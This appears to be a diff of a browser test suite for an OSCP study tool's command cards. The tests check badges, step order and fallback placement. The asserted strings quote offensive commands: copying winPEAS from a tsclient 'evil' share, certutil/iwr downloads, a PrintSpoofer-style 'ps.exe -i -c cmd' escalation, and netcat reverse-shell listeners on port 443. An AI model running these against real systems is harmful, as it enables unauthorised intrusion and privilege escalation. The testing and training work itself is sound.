@@ -317,7 +317,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     flags = [k for _, k, _ in lp]
     first = flags.index(True)
     chk('its Kali lines sit together after the on-box lines, none interleaved', first > 0 and all(flags[first:]) and not any(flags[:first]), str(flags))
-    chk('each Kali line carries the RUN ON KALI badge', all(b == 'RUN ON KALI — not in your shell' for _, k, b in lp if k), str([b for _, k, b in lp if k][:2]))
+    chk('each Kali line carries the RUN ON KALI badge', all(b == 'RUN ON KALI' for _, k, b in lp if k), str([b for _, k, b in lp if k][:2]))
     chk('no && chaining on the low-priv card', not any('&&' in c for c, _, _ in lp))
     chk('a Kali-only card shows no badges', js("phase='AD Set: 6 Spray & Paths';renderAll();return document.querySelectorAll('#checks .kali-badge').length") == 0)
     # route pickers default to the box's Access
@@ -380,17 +380,28 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
     w = rv('v3-sa-37')
     chk('WinPEAS card on an RDP box: Remmina, then the tsclient copy, then the file check, then the run',
-        w['on'] == ['RDP'] and w['steps'][1] == 'remmina -n' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
+        w['on'] == ['RDP'] and w['steps'][1] == '' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
         and w['steps'][3] == 'cmd /c "dir C:\\Windows\\Temp\\wp.exe"' and w['steps'][4].startswith('start /b'), str(w['steps'][:6]))
     chk('xfreerdp3 folds under Remmina, certutil and iwr fold under the copy with the share-name note',
         any(c.startswith('xfreerdp3') and 'Remmina is not set up' in t for c, t in w['fold'])
         and any(c.startswith('certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
         and any(c.startswith('powershell -c "iwr') for c, _ in w['fold']), str(w['fold'][:4]))
     chk('no HTTP-route certutil leaks into the RDP view as a primary', not any(c.startswith('certutil') for c in w['steps']))
+    chk('the Remmina line is a plain step: text, no code box, badged RUN ON KALI in the card accent',
+        js("""const b=[...document.querySelectorAll('.task-card[data-id="v3-sa-37"] .cmd-block.cmd-step')].find(b=>!b.classList.contains('access-hide'));
+            return !!b&&getComputedStyle(b.querySelector('.cmd-row')).display==='none'&&/Connect with your Remmina profile/.test(b.textContent)
+              &&b.querySelector('.kali-badge').textContent==='RUN ON KALI'
+              &&(()=>{const hex=v=>v.trim().replace(/^#(..)(..)(..)$/,(m,r,g,bb)=>'rgb('+parseInt(r,16)+', '+parseInt(g,16)+', '+parseInt(bb,16)+')');const cs=getComputedStyle(b.closest('.task-card'));const bg=getComputedStyle(b.querySelector('.kali-badge')).backgroundColor;return bg===hex(cs.getPropertyValue('--cat-deep'))||bg===hex(cs.getPropertyValue('--cat'))})()"""))
+    alts = js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');
+        return [...c.querySelectorAll('.cmd-list > .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>b.querySelector('code.cmd-code').textContent)""")
+    chk('PowerUp, Seatbelt and PrivescCheck are folded fallbacks, not numbered steps',
+        not any('PowerUp' in c or 'Seatbelt' in c or 'sb.exe' in c or 'PrivescCheck' in c for c in alts), str(alts))
+    lst = js("return data.flatMap(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);return L.map((c,n)=>c.cmd==='sudo rlwrap nc -lvnp 443'?[i.id,(L[n+1]||{}).cmd]:null).filter(Boolean)})")
+    chk('every sudo rlwrap listener is followed by the plain sudo nc fallback', lst and all(n == 'sudo nc -lvnp 443' for _, n in lst), str(lst[:3]))
     chk('the sectioned card still shows its install warning', 'Not in stock Kali' in js("return document.querySelector('.task-card[data-id=\"v3-sa-37\"] .cmd-list').textContent"))
     p = rv('v3-sa-39')
     chk('Potato card on RDP: Remmina primary, copies, a ps/gp file check before ps.exe -i',
-        p['on'] == ['RDP'] and 'remmina -n' in p['steps'] and p['steps'].index('cmd /c "dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
+        p['on'] == ['RDP'] and '' in p['steps'] and p['steps'].index('cmd /c "dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
     js("setAccessChoice('v3-sa-39','evil-winrm');renderAll()"); page.wait_for_timeout(500)
     p = rv('v3-sa-39')
     chk('Potato card on evil-winrm: the nc.exe check sits right before PrintSpoofer',
@@ -399,7 +410,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
       return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v4-ad-lowpriv','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
         .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
           const rdp=L.filter(c=>/RDP/.test(c.route||''));
-          return !(rdp.some(c=>c.cmd==='remmina -n')&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')))}).map(i=>i.id)""")
+          return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')))}).map(i=>i.id)""")
     chk('every tool-transfer card has the full RDP route and a file check', bad == [], str(bad))
     js("localStorage.removeItem('oscp-atlas-access');state.workspaces[0].access='';save();fields()")
 
